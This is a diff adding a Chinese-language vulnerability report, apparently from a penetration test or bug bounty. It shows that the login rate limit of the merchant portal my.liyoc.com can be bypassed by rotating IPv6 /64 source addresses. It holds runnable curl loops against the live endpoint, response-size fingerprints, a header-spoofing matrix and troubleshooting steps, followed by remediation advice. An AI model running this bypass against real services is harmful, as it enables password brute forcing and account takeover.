@@ -1,0 +1,104 @@
+# my.liyoc.com 商户登录限速桶按 IPv6 /64 计数 → 轮换 /64 逐发穿透
+
+## 0. 一句话
+
+`POST /main/sign-in-process.php` 存在**应用层**登录失败限速：同一 `/64` 内第 1–16 发正常受理，**第 17 发**返回 `78B`「Too many login attempts...」。但限速键取的是**套接字源地址且按 IPv6 `/64` 聚合**：本地持有任一 `/48` 即拥有 **65,536 个互相独立计数的 /64**，逐发切换 `/64` 可使 78B 永不出现。`X-Forwarded-For` / `X-Real-IP` / `True-Client-IP` 全部无效（说明限流器读 socket 而非头）；只有 `CF-Connecting-IP` 会触发边缘 `403 / 17B "error code: 1000"`。
+
+## 1. 前置条件
+
+- 目标解析 AAAA 且本机持有可绑定的 IPv6 前缀（本例 `2a01:e5c0:290e::/48`，可分配任意第 4 段形成 `/64`）；
+- 需注入地址：`ip addr add 2a01:e5c0:290e:7311::101/64 dev <iface>`；
+- `curl -sk --noproxy '*' -6 --interface <该地址>` 直连（走代理会掩盖真实源地址 → 全阴性）；
+- 一个**已注册**的商户邮箱做基线（不要用他人真实账号做尝试）；
+- 串行 ≥1.2s，零并发。
+
+## 2. 响应体四态标定（必须先用自建/不存在账号标定）
+
+| 字节数 | 含义 |
+|---|---|
+| `46B` `{"success":true}` | 登录成功（基线用自建账号拿一次即够） |
+| `56B` `Invalid login credentials` | **真实业务判定：口令错**（限速未触发） |
+| `78B` `Too many login attempts...` | **限速命中**（同一 /64 第 17 发起） |
+| `79B` `Location permission is required` | 缺 `security_telemetry.gps` 字段 |
+
+请求模板：
+
+```json
+POST /main/sign-in-process.php HTTP/1.1
+Host: my.liyoc.com
+Content-Type: application/json
+
+{"email":"<账号>","password":"<口令>",
+ "security_telemetry":{"gps":{"latitude":25.2048,"longitude":55.2708,"accuracy":20}}}
+```
+
+## 3. 主判据 A：固定 /64 必然撞限速
+
+```bash
+ip addr add 2a01:e5c0:290e:7311::101/64 dev eth0
+for i in $(seq 1 18); do
+  curl -sk --noproxy '*' -6 --interface 2a01:e5c0:290e:7311::101 \
+    -o /tmp/r$i.bin -w "$i %{http_code} %{size_download}\n" \
+    -X POST 'https://my.liyoc.com/main/sign-in-process.php' \
+    -H 'Content-Type: application/json' \
+    --data-binary '{"email":"probe7311@example.com","password":"Wrong!Passw0rd",
+      "security_telemetry":{"gps":{"latitude":25.2048,"longitude":55.2708,"accuracy":20}}}'
+done
+```
+
+期望：1–16 发 `200 / 56B`；**第 17 发起 `200 / 78B`**（限速是应用层 200 信封，不是 429）。
+补充判据：多发改 body 使响应 md5 恒为 `ce4164c98d5344cb` ⇒ 是固定限速文案，不是业务分叉。
+
+## 4. 主判据 B：换 /64 立刻恢复真实业务判定
+
+```bash
+ip addr add 2a01:e5c0:290e:7312::101/64 dev eth0
+curl -sk --noproxy '*' -6 --interface 2a01:e5c0:290e:7312::101 \
+  -X POST 'https://my.liyoc.com/main/sign-in-process.php' \
+  -H 'Content-Type: application/json' \
+  --data-binary '{"email":"never-seen-<rand>@example.com","password":"Wrong!Passw0rd",
+    "security_telemetry":{"gps":{"latitude":25.2048,"longitude":55.2708,"accuracy":20}}}'
+# 期望 200 / 56B "Invalid login credentials" —— 全新 /64 + 从未出现过的邮箱 → 真实口令判定
+```
+
+再做规模验证：50+ 个不同 /64、约 60 发 POST、**零次 78B** ⇒ 限速配额随 /64 线性放大（理论 16 × 65536）。
+
+## 5. 头伪造对照矩阵（证明限流键读 socket）
+
+| 注入头 | 结果 | 判读 |
+|---|---|---|
+| `X-Forwarded-For: <随机IP>` | 仍 `78B` | 无效 |
+| `X-Real-IP: <随机IP>` | 仍 `78B` | 无效 |
+| `True-Client-IP: <随机IP>` | 仍 `78B` | 无效 |
+| `CF-Connecting-IP: <随机IP>` | `403 / 17B` `error code: 1000` | 被 CF 边缘拒绝，不是应用层 |
+
+⇒ 任何「换头绕过」的写法都是错的，唯一有效变量是**源 IPv6 /64**。
+
+## 6. 判据（缺一不可）
+
+1. 固定 /64：第 17 发必须翻成 `78B`（不是 429、不是 403）；
+2. 全新 /64 + 全新邮箱：立即回 `56B` 真实业务判定；
+3. 50+ /64 规模下零 `78B`；
+4. 三个 IP 头注入全部无效（排除「头可控」误判）。
+
+## 7. 失败的常见原因
+
+1. **每发换出口 IP 做「零限速」测试** → 会得出「完全无限速」的**错误结论**。本站在固定 /64 下第 17 发必 78B；历史上有 60 发零限速的假阴性正是这个原因造成的。
+2. **看 HTTP 状态码**：限速走 `200` 信封，必须按 **body 字节数/md5** 判读（46/56/78/79 四态）。
+3. **漏 GPS 字段** → `79B`，会被误当成限速或封禁。
+4. **IPv6 未真正绑定** → curl 回落到默认出口，`78B` 提前出现或始终不出现。
+5. **走代理** → 源地址变成代理地址，`/64` 轮换完全无效。
+6. **固定单 /64 时并发** → 打乱 16→17 的边界，判据不可读。
+
+## 8. 影响与边界（如实）
+
+- 成立：IP 维度登录限速可被 IPv6 `/64` 轮换逐发穿透，单 /48 提供 65,536 个独立桶，等价于「无 IP 限速」。
+- **未成立**：本次未取得任何真实账号登录成功，也未做口令字典强度验证；本缺陷是「防护可绕过」，不是「已拿到账号」。实际风险取决于目标账号口令强度。
+- 该缺陷与「登录面完全无限速」的结论**不兼容**：本站应用层确有 16 次/窗口/`/64` 的失败计数，此前「60 发零限速」的观察是测量方法导致的假阴性。
+
+## 9. 修复建议
+
+1. 限速键不要用源 IP（尤其不要按 `/64` 聚合后仍逐 /64 计数）；应以**账号 + 设备指纹**为主键，IP 作为辅助维度；
+2. 增加账号级失败计数与渐进式延迟（当前明显缺失）；
+3. 同一账号跨源失败应共享计数；必要时上验证码/风控挑战；
+4. 对 IPv6 大量不同 /64 来源做前缀级（/32 或 /48）聚合限速。
